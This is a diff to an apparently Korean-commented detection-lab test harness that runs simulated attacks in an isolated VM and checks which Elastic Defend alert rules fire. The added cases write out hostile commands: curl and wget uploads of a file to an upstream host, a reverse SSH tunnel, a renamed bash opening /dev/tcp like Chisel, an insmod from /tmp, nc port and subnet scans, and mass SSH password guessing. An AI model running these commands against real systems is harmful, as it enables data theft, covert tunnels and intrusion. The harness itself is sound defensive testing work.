@@ -157,6 +157,7 @@ def rule_name(rule_id: str) -> str:
 # ── 공격 ──
 JAVA, KEYS, APPEND, FAIL_OK = "lab-java-shell", "lab-authorized-keys", "lab-system-file-append", lab.CUSTOM["rule_id"]
 NEW_IP = "5c495612-9992-49a7-afe3-0f647671fb60"
+MANY_FAILS = "lab-ssh-many-fails"
 # 처음 실행해서 확인한 결과. 달라지면 실패로 본다
 EXPECT = {
     "W1": {JAVA},  # 기본 룰은 java -jar 로 띄운 앱을 웹 서버로 알아보지 못한다
@@ -172,7 +173,15 @@ EXPECT = {
     "D1": {"aa895aea-b69c-4411-b110-8d7599634b30"},
     "D2": {"367409cf-6353-4319-9247-b8ef94e13888", "7bcbb3ac-e533-41ad-a612-d6c3bf666aba"},
     "S1": {FAIL_OK, NEW_IP},
-    "S2": {FAIL_OK, NEW_IP, "8cb84371-d053-4f4f-bce0-c74990e28f28", "1c27fa22-7727-4dd3-81c0-de6da5555feb"},
+    "E1": {"be70614d-4295-473c-a953-582aef41c865"},
+    "E2": {"8d8c0b55-ef27-4c20-959f-fa8dd3ac25e6"},
+    "K1": {"2339f03c-f53f-40fa-834b-40c5983fc41f", "d54b649d-46d0-4b4c-a9a7-1bc9fc458d3c"},
+    "T1": {"6ee947e9-de7e-4281-a55d-09289bdf947e"},
+    "T2": {"3f12325a-4cc6-410b-8d4c-9fbbeb744cfd"},
+    "N1": {"lab-port-scan"}, "N2": {"lab-subnet-scan"},
+    "X1": {MANY_FAILS, "fa210b61-b627-4e5e-86f4-17e8270656ab"},
+    "X2": {MANY_FAILS},  # 기본 룰은 계정별로 세어서 놓친다
+    "S2": {FAIL_OK, NEW_IP, MANY_FAILS, "8cb84371-d053-4f4f-bce0-c74990e28f28", "1c27fa22-7727-4dd3-81c0-de6da5555feb"},
 }
 # 울릴 때도 있고 아닐 때도 있는 룰. 접속과 자식 프로세스 생성의 순서를 보는데 둘이 몇 ms 차이라 기록 순서가 매번 다르다
 SOMETIMES = {"W3": {"48b3d2e3-f4e8-41e6-95e6-9b2091228db3"}}
@@ -183,7 +192,9 @@ def check() -> int:
     offset, start = sync_clock(), time.time()
     vm = run([*VM_COMPOSE, "ps", "-q", "vm"])
     upstream_ip = run(["docker", "inspect", "-f", '{{(index .NetworkSettings.Networks "otel-lab_default").IPAddress}}', run([*COMPOSE, "ps", "-q", "upstream"])])
-    ips = {k: f"10.213.{random.randint(1, 254)}.{random.randint(2, 254)}" for k in ("S1", "S2")}
+    # X 는 외부 IP 에서 온 공격이다. 공인 IP 대역을 쓰지만 --internal 네트워크라서 밖으로 나가지 않는다
+    ips = {k: f"{net}.{random.randint(1, 254)}.{random.randint(2, 254)}" for k, net in (("S1", "10.213"), ("S2", "10.213"), ("X1", "11.213"), ("X2", "11.213"))}
+    nets = {"S": (ALERT_NET, "10.213.0.0/16"), "X": (f"{ALERT_NET}-ext", "11.213.0.0/16")}
 
     def web(kind: str, cmd: str) -> str:
         return f"curl -fsS -G 127.0.0.1:{WEB[kind]}/run --data-urlencode {json.dumps(cmd)} -o /dev/null"
@@ -203,20 +214,32 @@ def check() -> int:
         "P8": ("있던 /etc/crontab 에 덧붙이기", f"cp -p /etc/crontab /root/{mark}.crontab; echo '# {mark}' >> /etc/crontab", "/etc/crontab"),
         "D1": ("시스템 로그 삭제", "touch /var/log/faillog; rm -f /var/log/faillog", "/var/log/faillog"),
         "D2": ("명령 기록 삭제", f"touch /home/{mark}/.bash_history; rm -f /home/{mark}/.bash_history", f"/home/{mark}/.bash_history"),
+        # 받는 쪽 포트는 닫혀 있다. 실제로 나가는 자료는 없다
+        "E1": ("curl 로 파일 내보내기", f"curl -s -m 3 -T /tmp/{mark}-data http://{upstream_ip}:4445/{mark}-curl", f"{mark}-curl"),
+        "E2": ("wget 으로 파일 내보내기", f"wget -q -T 3 -t 1 -O /dev/null --post-file=/tmp/{mark}-data http://{upstream_ip}:4445/{mark}-wget", f"{mark}-wget"),
+        "K1": ("/tmp 의 커널 모듈 올리기", f"zstd -dqf $(modinfo -n dummy) -o /tmp/{mark}-mod.ko; insmod /tmp/{mark}-mod.ko; rmmod dummy", f"{mark}-mod.ko"),
+        "T1": ("SSH 로 거꾸로 터널 열기", f"ssh -o BatchMode=yes -o ConnectTimeout=2 -N -R 18080:127.0.0.1:80 {mark}@{upstream_ip}", f"{mark}@"),
+        # Chisel 을 이름을 바꿔서 쓰는 것을 흉내 낸다. 인자와 접속하는 동작만 같다
+        "T2": ("이름을 바꾼 Chisel 터널", f"cp /bin/bash /tmp/{mark}-tun; /tmp/{mark}-tun -c 'exec 3<>/dev/tcp/{upstream_ip}/4445' client {upstream_ip}:4445 R:socks", f"{mark}-tun"),
+        "N1": ("한 서버의 포트 150개 훑기", f"cp /usr/bin/nc.openbsd /tmp/{mark}-port; /tmp/{mark}-port -z -w1 {upstream_ip} 1-150", f"{mark}-port"),
+        "N2": ("내부 주소 30개의 22번 포트 훑기", f"cp /usr/bin/nc.openbsd /tmp/{mark}-net; for i in $(seq 1 30); do /tmp/{mark}-net -z -w1 10.213.77.$i 22 & done; wait", f"{mark}-net"),
     }
     password_on = lab.PASSWORD_ON
     setup = "".join(f"useradd -m {u}; install -d -o {u} /home/{u}/.ssh; echo '# old' > /home/{u}/.ssh/authorized_keys; " for u in (mark, f"{mark}b"))
-    run(["docker", "network", "create", "--internal", "--subnet", "10.213.0.0/16", ALERT_NET], check=False)
-    run(["docker", "network", "connect", "--alias", "alert-vm", ALERT_NET, vm], check=False)
+    for net, subnet in nets.values():
+        run(["docker", "network", "create", "--internal", "--subnet", subnet, net], check=False)
+        run(["docker", "network", "connect", "--alias", "alert-vm", net, vm], check=False)
     base = " ".join(SSH)
     login = f"{base} -o BatchMode=yes appuser@alert-vm true"
     guess = (f"{base} -o PubkeyAuthentication=no -o PreferredAuthentications=password -o NumberOfPasswordPrompts=6 appuser@alert-vm true")
     plans = {"S1": ("3번 실패한 뒤 SSH 성공", "; ".join([f"{base} -o BatchMode=yes nobody-{mark}@alert-vm true"] * 3 + [login])),
-             "S2": ("비밀번호 72번 틀린 뒤 성공", " & ".join([guess] * 12) + f" & wait; {login}")}
+             "S2": ("비밀번호 72번 틀린 뒤 성공", " & ".join([guess] * 12) + f" & wait; {login}"),
+             "X1": ("외부 IP 가 한 계정으로 72번 실패", " & ".join([guess] * 12) + " & wait"),
+             "X2": ("외부 IP 가 계정 24개를 바꿔 가며 실패", f"for i in $(seq 1 24); do {guess.replace('Prompts=6 appuser@', f'Prompts=1 {mark}-$i@')} & done; wait")}
     done: dict[str, float] = {}
 
     def client(name: str) -> None:
-        run(["docker", "run", "--rm", "--init", "--network", ALERT_NET, "--ip", ips[name], "-v", "otel-lab-ebpf-vm_keys:/keys:ro",
+        run(["docker", "run", "--rm", "--init", "--network", nets[name[0]][0], "--ip", ips[name], "-v", "otel-lab-ebpf-vm_keys:/keys:ro",
              "-e", "SSH_ASKPASS=/bin/echo", "-e", "SSH_ASKPASS_REQUIRE=force", "--entrypoint", "bash", "otel-lab/ebpf-vm", "-c", plans[name][1]], check=False)
         done[name] = time.time()
 
@@ -226,17 +249,18 @@ def check() -> int:
         done.update({x.split()[1]: float(x.split()[2]) - offset for x in out.splitlines() if x.startswith("@@ ")})
 
     try:
-        root(setup)
+        root(f"{setup} echo lab > /tmp/{mark}-data")
         time.sleep(12)  # 준비 작업이 만든 알림이 먼저 지나가게 한다
         start = time.time()
         run([*COMPOSE, "exec", "-d", "upstream", "sh", "-c", "echo exit | timeout 40 nc -l -p 4444"])  # 리버스 셸을 받는 쪽
         root(f"printf 'PasswordAuthentication yes\\nMaxStartups 100\\n' > {password_on}; systemctl reload ssh")
-        lab.together([(server_side,), (client, "S1"), (client, "S2")])
+        lab.together([(server_side,), *((client, k) for k in plans)])
     finally:
         root(f"cat /root/{mark}.crontab > /etc/crontab && rm -f /root/{mark}.crontab; rm -f {password_on} /etc/systemd/system/{mark}.service /etc/cron.d/{mark} /etc/sudoers.d/{mark} /tmp/{mark}-*; systemctl reload ssh;"
              f" userdel -r {mark}; userdel -r {mark}b; true")
-        run(["docker", "network", "disconnect", ALERT_NET, vm], check=False)
-        run(["docker", "network", "rm", ALERT_NET], check=False)
+        for net, _ in nets.values():
+            run(["docker", "network", "disconnect", net, vm], check=False)
+            run(["docker", "network", "rm", net], check=False)
 
     needles = {**{k: v[2] for k, v in attacks.items()}, **ips}
     names = {**{k: v[0] for k, v in attacks.items()}, **{k: v[0] for k, v in plans.items()}}
@@ -245,9 +269,10 @@ def check() -> int:
 
     def hits(k: str) -> list[dict]:
         text = lambda x: json.dumps({**x, "host": ""}, ensure_ascii=False)  # noqa: E731
-        # 준비하면서 만든 파일의 알림을 공격으로 세지 않도록, 사건 시각이 공격 이후인 것만 센다
+        # 준비하면서 만든 파일의 알림을 공격으로 세지 않도록, 사건 시각이 공격 이후인 것만 센다. 준비는 12초 넘게 먼저 끝난다.
+        # Elastic Defend 가 찍는 시각이 VM 시계보다 1~2초 이를 때가 있어서(PC 절전 뒤로 추정) 여유를 둔다
         happened = lambda x: datetime.fromisoformat(x["event_time"]).timestamp() - offset  # noqa: E731
-        return [x for x in got if needles[k] in text(x) and (k in ips or happened(x) > done[k] - 0.5) and (k != "W3" or "리버스" in rule_name(x["rule_id"]) or f"{mark}-rev" in text(x))]
+        return [x for x in got if needles[k] in text(x) and (k in ips or happened(x) > done[k] - 5) and (k != "W3" or "리버스" in rule_name(x["rule_id"]) or f"{mark}-rev" in text(x))]
 
     good, delays = True, []
     print(f"marker={mark}, 윗단이 받은 알림 {len(got)}건 (서로 다른 id {len({x['id'] for x in got})}개)")
@@ -256,11 +281,12 @@ def check() -> int:
         found = hits(k)
         rules = {x["rule_id"] for x in found}
         delay = min((x["at"] for x in found), default=0) - done[k]
-        if found:
+        during = found and delay < 0  # 비밀번호를 계속 틀리는 공격은 끝나기 전에 울린다
+        if found and not during:
             delays.append(delay)
         ok = rules - SOMETIMES.get(k, set()) == EXPECT[k]
         good &= ok
-        print(f"| {k} | {names[k]} | {', '.join(sorted(map(rule_name, rules))) or '**없음**'} | {f'{delay:.1f}초' if found else '-'} | {'✅' if ok else '❌'} |")
+        print(f"| {k} | {names[k]} | {', '.join(sorted(map(rule_name, rules))) or '**없음**'} | {'공격 중' if during else f'{delay:.1f}초' if found else '-'} | {'✅' if ok else '❌'} |")
     delays.sort()
     if delays:
         print(f"도착까지 최소 {delays[0]:.1f}초, 중앙 {delays[len(delays) // 2]:.1f}초, 최대 {delays[-1]:.1f}초")
@@ -374,7 +400,9 @@ printf '[Service]\\nExecStart=/usr/bin/sleep 5\\n' > /etc/systemd/system/lab-app
 sed -i 's/^#*Compress=.*/Compress=yes/' /etc/systemd/journald.conf; systemctl restart systemd-journald
 tail -5 /var/log/syslog; ss -ltn; ps aux | head -3; df -h; cp /etc/hosts /tmp/hosts.bak; tar -czf /tmp/lab-logs.tgz -C /var/log dpkg.log
 logrotate -f /etc/logrotate.d/rsyslog; curl -s -o /dev/null http://127.0.0.1:8480/hello
-apt-get remove -y -qq tree >/dev/null; userdel -r lab-dev; rm -f /etc/systemd/system/lab-app.service /tmp/hosts.bak /tmp/lab-logs.tgz; crontab -r; systemctl daemon-reload; true""")
+echo '{}' > /tmp/lab-body.json; curl -s -m 2 -d @/tmp/lab-body.json http://10.213.99.9:8080/api; wget -q -O /dev/null http://127.0.0.1:8480/hello
+ssh -o BatchMode=yes -o ConnectTimeout=2 deploy@10.213.99.9 true; modprobe dummy; modprobe -r dummy
+apt-get remove -y -qq tree >/dev/null; userdel -r lab-dev; rm -f /etc/systemd/system/lab-app.service /tmp/hosts.bak /tmp/lab-logs.tgz /tmp/lab-body.json; crontab -r; systemctl daemon-reload; true""")
     time.sleep(30)
     got = [x for x in received(start) if x["type"] == "alert"]
     print(f"관리 작업 {time.time() - start - 30:.0f}초 동안 알림 {len(got)}건")
